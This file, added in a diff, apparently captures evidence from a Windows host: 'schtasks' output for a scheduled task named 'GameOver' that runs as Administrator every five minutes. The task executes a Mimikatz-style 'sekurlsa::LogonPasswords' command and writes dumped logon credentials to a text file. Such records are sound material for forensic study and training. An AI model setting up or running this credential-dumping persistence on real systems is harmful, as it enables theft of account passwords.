@@ -1,0 +1,32 @@
+=== schtasks /query /tn "GameOver" /fo LIST /v ===
+
+Folder: \
+HostName:                             EC2AMAZ-54OI1AN
+TaskName:                             \GameOver
+Next Run Time:                        12/27/2026 3:07:00 AM
+Status:                               Ready
+Logon Mode:                           Interactive only
+Last Run Time:                        12/27/2026 3:02:01 AM
+Last Result:                          -2146232576
+Author:                               EC2AMAZ-54OI1AN\Administrator
+Task To Run:                          C:\TMP\mim.exe sekurlsa::LogonPasswords > C:\TMP\o.txt
+Start In:                             N/A
+Comment:                              N/A
+Scheduled Task State:                 Enabled
+Idle Time:                            Disabled
+Power Management:                     Stop On Battery Mode, No Start On Batteries
+Run As User:                          Administrator
+Delete Task If Not Rescheduled:       Disabled
+Stop Task If Runs X Hours and X Mins: 72:00:00
+Schedule:                             Scheduling data is not available in this format.
+Schedule Type:                        One Time Only, Minute 
+Start Time:                           7:12:00 PM
+Start Date:                           10/12/2019
+End Date:                             N/A
+Days:                                 N/A
+Months:                               N/A
+Repeat: Every:                        0 Hour(s), 5 Minute(s)
+Repeat: Until: Time:                  None
+Repeat: Until: Duration:              Disabled
+Repeat: Stop If Still Running:        Disabled
+
